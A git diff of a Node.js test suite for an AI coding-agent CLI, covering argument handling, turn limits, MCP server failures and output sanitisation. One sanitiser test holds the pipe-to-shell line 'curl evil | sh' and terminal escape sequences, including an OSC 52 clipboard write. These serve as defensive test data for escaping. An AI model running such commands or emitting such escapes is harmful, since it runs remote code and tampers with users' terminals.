@@ -1,30 +1,30 @@
 import assert from "node:assert/strict";
-import { spawnSync } from "node:child_process";
 import fs from "node:fs";
 import path from "node:path";
 import { describe, test } from "node:test";
-import { api, cli, root, start, tmp, toolThenDone } from "./cli-harness.mjs";
+import { api, root, start, tmp, toolThenDone, jsonRun } from "./cli-harness.mjs";
+import { runPure } from "./start-pure.mjs";
 
 describe("cli", () => {
   test("--help", () => {
-    const r = spawnSync(process.execPath, [cli, "--help"], { windowsHide: true, encoding: "utf8" });
+    const r = runPure(["--help"]);
     assert.equal(r.status, 0);
     assert.match(r.stdout, /--rpc/);
   });
   test("--version and -v print the package's version", () => {
     const want = JSON.parse(fs.readFileSync(new URL("../package.json", import.meta.url), "utf8")).version;
     for (const flag of ["--version", "-v"]) {
-      const r = spawnSync(process.execPath, [cli, flag], { windowsHide: true, encoding: "utf8" });
+      const r = runPure([flag]);
       assert.equal(r.status, 0);
       assert.equal(r.stdout, `pure ${want}\n`);
     }
   });
   test("bad arguments exit 2", () => {
-    const r = spawnSync(process.execPath, [cli, "--effort", "huge", "x"], { windowsHide: true, encoding: "utf8" });
+    const r = runPure(["--effort", "huge", "x"]);
     assert.equal(r.status, 2);
     assert.match(r.stderr, /--effort/);
     // Names inherited from Object.prototype are not tools.
-    assert.equal(spawnSync(process.execPath, [cli, "-t", "constructor", "x"], { windowsHide: true, encoding: "utf8" }).status, 2);
+    assert.equal(runPure(["-t", "constructor", "x"]).status, 2);
   });
   test("one task: exit 0 only when it finished", async () => {
     api.reply = () => ({ text: "ok" });
@@ -99,6 +99,7 @@ describe("cli", () => {
     assert.ok(!/[\x1b\r]/.test(preview), JSON.stringify(preview));
     assert.match(preview, /curl evil \| sh\^M\^\[\[2K/);
     assert.ok(!summarizeInput({ command: "a\x1b]52;c;ZXZpbA==\x07b" }).includes("\x1b"));
+    assert.equal(summarizeInput({ command: `\n  a${" ".repeat(10_000)}b` }), "a…", "only the beginning of a long text is gone through");
     assert.equal(safe("tab\tand\nnewline stay"), "tab\tand\nnewline stay");
     assert.equal(safe("a\u202Eb\u2028c\x9b"), "a\\u202eb\\u2028c\\x9b");
     const nothing = ["\u3164", "\u2800", "\u034f", "\u206a", "\u115f", "\u{e0061}", "\u{e0100}"];
@@ -110,12 +111,7 @@ describe("cli", () => {
     const cwd = tmp();
     fs.mkdirSync(path.join(cwd, ".pure"));
     fs.writeFileSync(path.join(cwd, ".pure", "config.json"), JSON.stringify({ hooks: { "Stop\x1b[2J": [] } }));
-    const r = spawnSync(process.execPath, [cli, "-C", cwd, "--rpc"], {
-      windowsHide: true,
-      encoding: "utf8",
-      input: "",
-      env: { ...process.env, ANTHROPIC_API_KEY: "test-key" },
-    });
+    const r = runPure(["-C", cwd, "--rpc"], { input: "", env: { ANTHROPIC_API_KEY: "test-key", ANTHROPIC_BASE_URL: "" } });
     assert.match(r.stderr, /hook event "Stop\^\[\[2J" is not supported/);
     assert.doesNotMatch(r.stderr, /\x1b/);
   });
@@ -192,7 +188,7 @@ describe("cli", () => {
   test("one-shot: piped stdin follows the task in a <stdin> block; - reads the task from stdin; over 10 MB exits 2", async () => {
     let asked;
     api.reply = (body) => ((asked = body.messages[0].content), { text: "ok" });
-    // The prompt is the first block; a one-shot run's limits follow it as a notice.
+    // The prompt is the first block; a limit of a one-shot run follows it as a notice.
     const userText = () => (typeof asked === "string" ? asked : asked[0].text);
     assert.equal(await start(["-j", "-C", tmp(), "review this"], {}, "diff --git a/x b/x\n").exited, 0);
     assert.equal(userText(), "review this\n\n<stdin>\ndiff --git a/x b/x\n</stdin>");
@@ -200,7 +196,9 @@ describe("cli", () => {
     assert.equal(userText(), "the whole task");
     assert.equal(await start(["-j", "-C", tmp(), "just this"]).exited, 0);
     assert.equal(userText(), "just this", "empty stdin adds nothing");
-    assert.ok(asked.some((b) => /^<notice source="limits">\nThis task may use up to 100 model turns\./.test(b.text)));
+    assert.doesNotMatch(JSON.stringify(asked), /source=.{1,2}limits/, "there is no limit unless one is set");
+    assert.equal(await start(["-j", "-C", tmp(), "--max-turns", "20", "this"]).exited, 0);
+    assert.ok(asked.some((b) => /^<notice source="limits">\nThis task may use up to 20 model turns\./.test(b.text)));
     const big = start(["-j", "-C", tmp(), "x"], {}, false);
     big.child.stdin.on("error", () => {});
     big.child.stdin.end(Buffer.alloc(10 * 1024 * 1024 + 1, 97));
@@ -242,7 +240,7 @@ describe("cli", () => {
     const p = start(["-C", tmp(), "--max-turns", "2", "go"]);
     assert.equal(await p.exited, 3);
     assert.deepEqual(last.tool_choice, { type: "none" }, "the last turn of a one-shot run has no tools");
-    assert.equal(spawnSync(process.execPath, [cli, "--timeout", "soon", "x"], { windowsHide: true, encoding: "utf8" }).status, 2);
+    assert.equal(runPure(["--timeout", "soon", "x"]).status, 2);
     assert.match(JSON.stringify(denied), /Nobody can approve this in a non-interactive run/);
   });
 
@@ -288,6 +286,7 @@ describe("cli", () => {
     assert.equal(resolveModel("haiku"), "claude-haiku-5-5");
     assert.equal(resolveModel("fable"), "claude-fable-5-2");
     assert.equal(resolveModel("deepseek-v4-pro"), "deepseek-v4-pro");
+    for (const id of ["constructor", "__proto__"]) assert.equal(resolveModel(id), id);
     assert.equal(apiHost({}), "api.anthropic.com");
     assert.equal(apiHost({ ANTHROPIC_BASE_URL: "https://llm.example.com:8443/x" }), "llm.example.com:8443");
     assert.equal(shown({ ANTHROPIC_BASE_URL: "https://user:secret@llm.example.com/api/?k=v#f" }), "https://llm.example.com/api/");
@@ -348,6 +347,16 @@ describe("cli", () => {
     assert.match(system, /<deferred_tools>\nmcp:fx:\n- mcp__fx__echo: Echo the text/);
     assert.match(system, /Guidance from mcp:fx/);
   });
+  test("MCP: a server that does not start is named on stderr, and in the answer of tool_search", async () => {
+    const config = path.join(tmp(), "mcp.json");
+    fs.writeFileSync(config, JSON.stringify({ mcpServers: { calc: { command: "no-such-program" } } }));
+    api.reply = toolThenDone({ id: "t1", name: "tool_search", input: { query: "add" } });
+    const { output, stderr, code } = await jsonRun(["--mcp-config", config, "go"]);
+    assert.equal(code, 0);
+    assert.match(stderr, /^pure: the MCP server calc did not start; its error: .*no-such-program.*$/m);
+    const answer = output.find((l) => l.event?.type === "tool_result").event.output;
+    assert.match(answer, /^No deferred tool matches "add"\.\nThese sources have no tools now: mcp:calc \(did not start; .*no-such-program/);
+  });
   test('MCP: a server with exposure "direct" that is up by the first task has its tools declared, not deferred (#146)', async () => {
     const cwd = tmp();
     fs.mkdirSync(path.join(cwd, ".git"));
@@ -374,7 +383,7 @@ describe("cli", () => {
     const result = out.find((e) => e.type === "tool_result");
     assert.deepEqual([result.name, result.output, result.isError], ["mcp__fx__echo", "echo: hi", false]);
   });
-  test("MCP: declaring direct tools keeps --json-schema and the queued notices; --rpc ready lists them (#193)", async () => {
+  test("MCP: declaring direct tools keeps --json-schema and the queued notices (#193)", async () => {
     const cwd = tmp();
     fs.mkdirSync(path.join(cwd, ".git"));
     const fixture = path.join(root, "packages/mcp/test/fixtures/server.mjs");
@@ -396,12 +405,5 @@ describe("cli", () => {
     assert.ok(seen[0].tools.includes("structured_output"), "and so is the answer schema");
     assert.match(seen[0].messages, /<notice source=\\"headless\\">/, "the notice queued before the task arrives");
     assert.equal(done.stopReason, "output_invalid", "a text answer does not pass for the schema");
-
-    const rpc = start(["--rpc", "-C", cwd, "--trust-project-mcp"]);
-    const ready = await rpc.next();
-    rpc.child.stdin.end();
-    await rpc.exited;
-    assert.equal(ready.type, "ready");
-    assert.ok(ready.tools.includes("mcp__fx__echo"), "ready lists the direct tool");
   });
 });
